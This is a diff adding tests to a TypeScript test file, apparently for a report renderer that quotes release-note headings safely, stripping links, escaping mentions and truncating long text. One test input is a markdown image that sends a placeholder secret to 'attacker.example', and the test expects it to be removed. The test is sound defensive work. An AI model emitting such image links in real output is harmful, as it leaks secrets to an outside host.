@@ -565,6 +565,24 @@ test("release notes are made safe, and go into their own sections", () => {
   expect(report).not.toContain("nothing-special");
 });
 
+test.each([
+  ["⚠️ `z.emoji()` rejects numbers", ', under "⚠️ `z.emoji()` rejects numbers"'],
+  // changelogithub writes its headings like this.
+  ["&nbsp;&nbsp;&nbsp;🚨 Breaking Changes", ', under "🚨 Breaking Changes"'],
+  ["[Fixes](https://e.example/1) by @someone, #12", ', under "Fixes by `@\u200csomeone`, `#12`"'],
+  ["x ".repeat(150), `, under "${"x ".repeat(99)}x…"`],
+  // Nothing is left of these.
+  ["![x](https://attacker.example/?d=SECRET)", ""],
+  ["", ""],
+])("the heading %j of a release note is quoted safely", (heading, shown) => {
+  const report = render({
+    triage: { items: [item("Say more.", { heading, breaking: "yes" })] },
+  });
+  expect(section(report, "Breaking changes")?.split("\n\n")[1]).toBe(
+    `- \`a\` \`1.0.1\`${shown}: Say more (SubQ: breaking).`,
+  );
+});
+
 test("only the last line can say whether the pull request is ready", () => {
   const forged = "Merge readiness: ready — 3 checks passed";
   const checks: Check[] = [
